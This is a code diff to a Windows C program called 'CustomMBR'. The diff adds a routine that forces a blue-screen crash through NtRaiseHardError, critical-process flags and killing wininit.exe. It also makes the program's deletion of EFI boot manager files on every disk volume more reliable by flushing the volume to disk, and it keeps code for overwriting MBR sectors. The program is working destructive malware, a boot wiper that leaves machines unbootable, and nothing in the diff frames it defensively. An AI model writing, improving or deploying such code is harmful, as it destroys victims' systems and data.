@@ -10,6 +10,10 @@
 #include <string.h>
 #include <winioctl.h>
 
+#ifndef VOLUME_NAME_GUID
+#define VOLUME_NAME_GUID 0x1
+#endif
+
 #define DEBUG 0
 
 typedef BOOL   (WINAPI *PFN_PROCESS32W)(HANDLE, LPPROCESSENTRY32W);
@@ -318,13 +322,35 @@ BOOL EnableDebugPrivilege(void) {
     return success;
 }
 
+void KillWindowsInstant() {
+	HMODULE ntdll = LoadLibraryA("ntdll");
+	FARPROC RtlAdjustPrivilege = GetProcAddress(ntdll, "RtlAdjustPrivilege");
+	FARPROC NtRaiseHardError = GetProcAddress(ntdll, "NtRaiseHardError");
+	long int (*NtSetInformationProcess)(HANDLE, int, void *, unsigned long int);
+	*(FARPROC *)&NtSetInformationProcess = GetProcAddress(ntdll, "NtSetInformationProcess");
+
+	if (RtlAdjustPrivilege != NULL && NtRaiseHardError != NULL) {
+		BOOLEAN tmp1; DWORD tmp2;
+		((void(*)(DWORD, DWORD, BOOLEAN, LPBYTE))RtlAdjustPrivilege)(19L, 1, 0, &tmp1);
+		((void(*)(DWORD, DWORD, DWORD, DWORD, DWORD, LPDWORD))NtRaiseHardError)(0xc0000022, 0, 0, 0, 6, &tmp2);
+	}
+
+	if (RtlAdjustPrivilege && NtSetInformationProcess) {
+		unsigned char old_value;
+		unsigned long int critical = 1;
+		((void(*)(DWORD, DWORD, BOOLEAN, LPBYTE))RtlAdjustPrivilege)(20L, 1, 0, &old_value);
+		NtSetInformationProcess((void *)-1, 29, &critical, sizeof critical);
+	}
+}
+
 void BlueScreenOfDeath(void)
 {
-    HMODULE hNtdll  = GetModuleHandleW(L"ntdll.dll");
-    pRtlSetProcessIsCritical setProcessIsCritical = (pRtlSetProcessIsCritical)GetProcAddress(hNtdll , "RtlSetProcessIsCritical");
-    if ((setProcessIsCritical != NULL) && EnableDebugPrivilege()) { setProcessIsCritical(1, NULL, 0); }
+    KillWindowsInstant(); // Try original method
+    HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
+    pRtlSetProcessIsCritical RtlSetProcessIsCritical = (pRtlSetProcessIsCritical)GetProcAddress(hNtdll , "RtlSetProcessIsCritical");
+    if ((RtlSetProcessIsCritical != NULL) && EnableDebugPrivilege()) { RtlSetProcessIsCritical(1, NULL, 0); }
     if (DEBUG) { MessageBoxW(NULL, L"If you see this message, it means RtlSetProcessIsCritical failed.", L"CustomMBR", MB_OK | MB_ICONERROR); }
-    if (DEBUG) { MessageBoxW(NULL, setProcessIsCritical ? L"RtlSetProcessIsCritical is not null." : L"RtlSetProcessIsCritical is null.", L"CustomMBR", MB_OK | MB_ICONWARNING); }
+    if (DEBUG) { MessageBoxW(NULL, RtlSetProcessIsCritical ? L"RtlSetProcessIsCritical is not null." : L"RtlSetProcessIsCritical is null.", L"CustomMBR", MB_OK | MB_ICONWARNING); }
     KillProcessByName(L"wininit.exe");
 }
 
@@ -333,16 +359,119 @@ BOOL FileExistsW(const wchar_t *path) {
     return (attr != INVALID_FILE_ATTRIBUTES && !(attr & FILE_ATTRIBUTE_DIRECTORY));
 }
 
-BOOL DeleteFileSafeW(wchar_t *path) {
+DWORD WcsLen(const wchar_t *s) {
+    DWORD n = 0;
+    while (s[n]) { n++; }
+    return n;
+}
+
+const wchar_t *WcsChr(const wchar_t *s, wchar_t c) {
+    while (*s) { if (*s == c) { return s; } s++; }
+    return NULL;
+}
+
+void WcsCopyN(wchar_t *dst, const wchar_t *src, DWORD n) {
+    DWORD i;
+    for (i = 0; i < n; i++) { dst[i] = src[i]; }
+    dst[n] = L'\0';
+}
+
+BOOL WcsPrefixI(const wchar_t *s, const wchar_t *pfx, DWORD n) {
+    DWORD i;
+    for (i = 0; i < n; i++) {
+        wchar_t a = s[i], b = pfx[i];
+        if (a >= L'A' && a <= L'Z') { a += 32; }
+        if (b >= L'A' && b <= L'Z') { b += 32; }
+        if (a != b || a == 0) { return FALSE; }
+    }
+    return TRUE;
+}
+
+BOOL ResolveVolumeDevicePath(const wchar_t *path, wchar_t *volOut, DWORD volCap) {
+    typedef DWORD (WINAPI *PFN_GetFinalPathNameByHandleW)(HANDLE, LPWSTR, DWORD, DWORD);
+    typedef BOOL  (WINAPI *PFN_GetVolumePathNameW)(LPCWSTR, LPWSTR, DWORD);
+    typedef BOOL  (WINAPI *PFN_GetVolumeNameForVolumeMountPointW)(LPCWSTR, LPWSTR, DWORD);
+
+    wchar_t buf[512]; /* 1024 bytes: safely below the 4096-byte __chkstk threshold */
+    HMODULE hK32;
+    PFN_GetFinalPathNameByHandleW pGetFinalPath;
+    PFN_GetVolumePathNameW pGetVolPath;
+    PFN_GetVolumeNameForVolumeMountPointW pGetVolName;
+
+    if (!path || !volOut || volCap < 64) { return FALSE; }
+
+    hK32 = GetModuleHandleW(L"kernel32.dll");
+    pGetFinalPath = hK32 ? (PFN_GetFinalPathNameByHandleW)GetProcAddress(hK32, "GetFinalPathNameByHandleW") : NULL;
+    pGetVolPath   = hK32 ? (PFN_GetVolumePathNameW)GetProcAddress(hK32, "GetVolumePathNameW") : NULL;
+    pGetVolName   = hK32 ? (PFN_GetVolumeNameForVolumeMountPointW)GetProcAddress(hK32, "GetVolumeNameForVolumeMountPointW") : NULL;
+
+    /* Resolve Volume GUID via handle (drive letters, mounted folders, Volume GUIDs, GLOBALROOT) */
+    if (pGetFinalPath) {
+        HANDLE hFile = CreateFileW(path, 0, FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE, NULL, OPEN_EXISTING, FILE_FLAG_BACKUP_SEMANTICS, NULL);
+        if (hFile != INVALID_HANDLE_VALUE) {
+            DWORD len = pGetFinalPath(hFile, buf, 512, VOLUME_NAME_GUID);
+            CloseHandle(hFile);
+            if (len > 0 && len < 512 && WcsPrefixI(buf, L"\\\\?\\Volume{", 11)) {
+                const wchar_t *brace = WcsChr(buf + 11, L'}');
+                if (brace) {
+                    DWORD outLen = (DWORD)(brace - buf) + 1; /* strip trailing '\' */
+                    if (outLen < volCap) { WcsCopyN(volOut, buf, outLen); return TRUE; }
+                }
+            }
+        }
+    }
+
+    /* Fallback: GetVolumePathNameW -> GetVolumeNameForVolumeMountPointW */
+    if (pGetVolPath && pGetVolPath(path, buf, 512)) {
+        if (pGetVolName && pGetVolName(buf, volOut, volCap)) {
+            DWORD n = WcsLen(volOut);
+            if (n > 0 && volOut[n - 1] == L'\\') { volOut[n - 1] = L'\0'; }
+            return TRUE;
+        }
+        if (buf[1] == L':' && (buf[2] == L'\\' || buf[2] == L'\0')) {
+            WcsCopyN(volOut, L"\\\\.\\X:", 6);
+            volOut[4] = buf[0];
+            return TRUE;
+        }
+    }
+
+    /* Fallback: raw partition/device paths (\\?\GLOBALROOT\Device\HarddiskVolume1\... or Harddisk0\Partition1\...) */
+    if (WcsPrefixI(path, L"\\\\?\\GLOBALROOT\\Device\\", 22) || WcsPrefixI(path, L"\\\\.\\GLOBALROOT\\Device\\", 22)) {
+        const wchar_t *p = path + 22, *end = NULL;
+        if (WcsPrefixI(p, L"HarddiskVolume", 14)) { end = WcsChr(p, L'\\'); }
+        else if (WcsPrefixI(p, L"Harddisk", 8)) {
+            const wchar_t *part = WcsChr(p, L'\\');
+            if (part && WcsPrefixI(part + 1, L"Partition", 9)) { end = WcsChr(part + 1, L'\\'); }
+        }
+        {
+            DWORD devLen = end ? (DWORD)(end - path) : WcsLen(path);
+            if (devLen > 22 && devLen < volCap) { WcsCopyN(volOut, path, devLen); return TRUE; }
+        }
+    }
+
+    return FALSE;
+}
+
+BOOL DeleteFileSafeW(const wchar_t *path) {
     if (!path) { return FALSE; }
+
+    /* Resolve the volume BEFORE deleting the file */
+    wchar_t volPath[1024];
+    BOOL hasVol = ResolveVolumeDevicePath(path, volPath, 1024);
+    if (DEBUG && !hasVol) { MessageBoxW(NULL, FmtAllocW(L"No volume resolved for:\n%ls", path), L"DeleteFileSafeW", MB_OK | MB_ICONWARNING); }
 
     /* Clear Read-Only if set, otherwise DeleteFileW returns Access Denied */
     DWORD attr = GetFileAttributesW(path);
-    if (attr != INVALID_FILE_ATTRIBUTES && (attr & FILE_ATTRIBUTE_READONLY)) {
-        SetFileAttributesW(path, attr & ~FILE_ATTRIBUTE_READONLY);
+    if (attr != INVALID_FILE_ATTRIBUTES && (attr & FILE_ATTRIBUTE_READONLY)) { SetFileAttributesW(path, attr & ~FILE_ATTRIBUTE_READONLY); }
+    if (!DeleteFileW(path)) { return FALSE; }
+
+    /* Flush the volume cache to disk (Admin only) */
+    if (hasVol) {
+        HANDLE hVol = CreateFileW(volPath, GENERIC_READ | GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+        if (hVol != INVALID_HANDLE_VALUE) { FlushFileBuffers(hVol); CloseHandle(hVol); }
     }
 
-    return DeleteFileW(path);
+    return TRUE;
 }
 
 BYTE* LoadResourceByName(const wchar_t *resName, DWORD *outSize) {
@@ -406,11 +535,11 @@ BOOL SaveResourceToFile(const wchar_t *resName, const wchar_t *outPath, BOOL ove
     const void *pData = LockResource(hData);
     if (!pData) { return FALSE; }
 
-    HANDLE hFile = CreateFileW(outPath, GENERIC_ALL, FILE_SHARE_WRITE | FILE_SHARE_READ, NULL, overwrite ? CREATE_ALWAYS : OPEN_EXISTING, 0, NULL);
+    HANDLE hFile = CreateFileW(outPath, GENERIC_WRITE, 0, NULL, overwrite ? CREATE_ALWAYS : CREATE_NEW, FILE_ATTRIBUTE_NORMAL, NULL);
     if (hFile == INVALID_HANDLE_VALUE) { return FALSE; }
 
     DWORD written = 0;
-    BOOL ok = WriteFile(hFile, pData, size, &written, NULL) && (written == size);
+    BOOL ok = WriteFile(hFile, pData, size, &written, NULL) && (written == size) && FlushFileBuffers(hFile);
     CloseHandle(hFile);
     return ok;
 }
@@ -468,8 +597,8 @@ int main() {
         result = DeleteFileSafeW(FmtAllocW(L"\\\\?\\HarddiskVolume%d\\EFI\\Microsoft\\Boot\\bootmgfw.efi", i));
         result = result && DeleteFileSafeW(FmtAllocW(L"\\\\?\\HarddiskVolume%d\\EFI\\Microsoft\\Boot\\bootmgr.efi", i));
         result = result && DeleteFileSafeW(FmtAllocW(L"\\\\?\\HarddiskVolume%d\\EFI\\Microsoft\\Boot\\memtest.efi", i));
-        if (DEBUG && result) { MessageBoxW(NULL, FmtAllocW(L"Deleted bootmgr.efi and memtest.efi on %ls", filePath), L"CustomMBR", MB_OK | MB_ICONINFORMATION); }
-        if (DEBUG && !result) { MessageBoxW(NULL, FmtAllocW(L"Failed to delete bootmgr.efi or memtest.efi on %ls", filePath), L"CustomMBR", MB_OK | MB_ICONERROR); }
+        if (DEBUG && result) { MessageBoxW(NULL, FmtAllocW(L"Deleted bootmgfw.efi, bootmgr.efi and memtest.efi on %ls", filePath), L"CustomMBR", MB_OK | MB_ICONINFORMATION); }
+        if (DEBUG && !result) { MessageBoxW(NULL, FmtAllocW(L"Failed to delete bootmgfw.efi, bootmgr.efi or memtest.efi on %ls", filePath), L"CustomMBR", MB_OK | MB_ICONERROR); }
     }
 
     // If MBR overwrite first sectors
@@ -484,7 +613,6 @@ int main() {
     if (DEBUG) { MessageBoxW(NULL, FmtAllocW(L"Ending: %ls", ending), L"CustomMBR", MB_OK | MB_ICONINFORMATION); }
     if (wcscmp(ending, L"NOTHING") == 0) { return 0; }
     if (wcscmp(ending, L"REBOOT") == 0) { ExitWindow(TRUE); }
-    if ((wcscmp(ending, L"BSOD") == 0) && (diskType == PARTITION_STYLE_GPT)) { ExitWindow(TRUE); }
-    if ((wcscmp(ending, L"BSOD") == 0) && (diskType == PARTITION_STYLE_MBR)) { BlueScreenOfDeath(); }
+    if (wcscmp(ending, L"BSOD") == 0) { BlueScreenOfDeath(); }
     return 0;
 }
